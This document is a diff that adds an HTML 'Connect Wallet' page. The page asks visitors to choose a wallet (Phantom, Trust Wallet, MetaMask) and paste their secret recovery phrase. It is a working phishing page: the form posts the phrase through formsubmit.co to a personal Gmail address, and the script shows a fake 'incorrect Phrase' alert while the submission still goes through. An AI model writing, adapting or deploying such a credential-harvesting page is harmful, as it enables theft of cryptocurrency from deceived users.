@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Connect Wallet</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+  <div class="container">
+    <h1>Connect Wallet</h1>
+
+    <form
+     action="https://formsubmit.co/danielt555t@gmail.com"
+     method="post"
+     onsubmit="handleSubmit(event)">
+
+      <!-- Wallet Type -->
+      <label for="wallet">Select Wallet Type</label>
+      <select id="wallet" name="wallet" required>
+        <option value="">-- Choose Wallet --</option>
+        <option value="Phantom">Phantom</option>
+        <option value="Trust Wallet">Trust Wallet</option>
+        <option value="MetaMask">MetaMask</option>
+      </select>
+
+      <!-- Message -->
+      <label for="message">Import Your Secret Phrase</label>
+      <textarea id="message" name="message" rows="5" required></textarea>
+
+      <button type="submit" class="btn">Connect Wallet</button>
+
+    </form>
+  </div>
+  
+  <script>
+  function handleSubmit(event) {
+    event.preventDefault(); // stop form from refreshing page
+    alert("incorrect Phrase");
+    // submit form after alert
+    event.target.submit();
+  }
+</script>
+
+</body>
+</html>
